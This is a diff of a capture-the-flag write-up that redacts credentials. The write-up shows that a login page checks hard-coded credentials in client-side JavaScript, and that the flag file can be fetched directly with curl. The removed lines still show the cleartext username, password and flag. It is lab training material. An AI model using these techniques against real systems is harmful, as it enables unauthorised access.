@@ -20,13 +20,13 @@ By inspecting the homepage (`index.html`), we discover a link to `login.html`. U
 curl -s http://<TARGET_IP>/login.html | grep -A 18 "function authenticate"
 ```
 
-**Vulnerable JavaScript Code:**
+**Vulnerable JavaScript Code (values redacted):**
 ```javascript
 function authenticate() {
   a = document.getElementById('uname')
   b = document.getElementById('pass')
   const RevereString = str => [...str].reverse().join('');
-  if (a.value=="h3ck3rBoi" & b.value==RevereString("54321@terceSrepuS")) {
+  if (a.value=="<redacted>" & b.value==RevereString("<redacted>")) {
     var xhttp = new XMLHttpRequest();
     xhttp.onreadystatechange = function() {
       if (this.readyState == 4 && this.status == 200) {
@@ -35,7 +35,7 @@ function authenticate() {
         document.getElementById("rm").remove() ;
       }
     };
-    xhttp.open("GET", "RandomLo0o0o0o0o0o0o0o0o0o0gpath12345_Flag_"+a.value+"_"+b.value+".txt", true);
+    xhttp.open("GET", "<long-random-path>_Flag_"+a.value+"_"+b.value+".txt", true);
     xhttp.send();
   }
   else {
@@ -46,23 +46,23 @@ function authenticate() {
 
 ### 2. Analyzing the Vulnerability
 Authentication is handled entirely **client-side** in JavaScript:
-* **Username (`a.value`):** `h3ck3rBoi`
-* **Password (`b.value`):** The reverse of `"54321@terceSrepuS"`, which gives **`SuperSecret@12345`** (verified with `echo "54321@terceSrepuS" | rev`).
+* **Username (`a.value`):** hard-coded in the script (redacted).
+* **Password (`b.value`):** a string reversed by a helper function, so it is readable by anyone who reverses it (redacted).
 * **Flag Location:** Once authenticated, the script sends a `GET` request to a dynamically constructed `.txt` file containing both credentials in its filename.
 
 ### 3. Retrieving the Flag
-We reconstruct the exact target path in Bash and fetch the flag directly via `curl`:
+We rebuild the exact target path in Bash and fetch the flag directly via `curl`:
 
 ```bash
-USER="h3ck3rBoi"
-PASS="SuperSecret@12345"
-PATH_FILE="RandomLo0o0o0o0o0o0o0o0o0o0gpath12345_Flag_${USER}_${PASS}.txt"
+USER="<redacted>"
+PASS="<redacted>"
+PATH_FILE="<long-random-path>_Flag_${USER}_${PASS}.txt"
 curl -i "http://<TARGET_IP>/${PATH_FILE}"
 ```
 
 **Flag:**
 ```text
-flag{edb0be532c540b1a150c3a7e85d2466e}
+flag{...} (redacted)
 ```
 
 ---
